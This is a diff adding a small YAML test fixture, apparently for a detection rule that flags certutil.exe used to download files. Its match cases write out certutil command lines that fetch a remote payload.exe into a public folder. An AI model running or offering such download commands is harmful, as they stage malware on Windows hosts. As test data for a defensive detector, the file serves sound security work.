@@ -1,0 +1,14 @@
+match:
+  - description: download with urlcache
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil.exe -urlcache -split -f http://198.51.100.7/payload.exe C:\Users\Public\p.exe
+  - description: verifyctl variant over https
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil -verifyctl -f -split https://example.org/a.txt
+nomatch:
+  - description: decoding a local file
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil -decode C:\temp\in.b64 C:\temp\out.bin
+  - description: clearing the URL cache, no URL involved
+    Image: C:\Windows\System32\certutil.exe
+    CommandLine: certutil -urlcache * delete
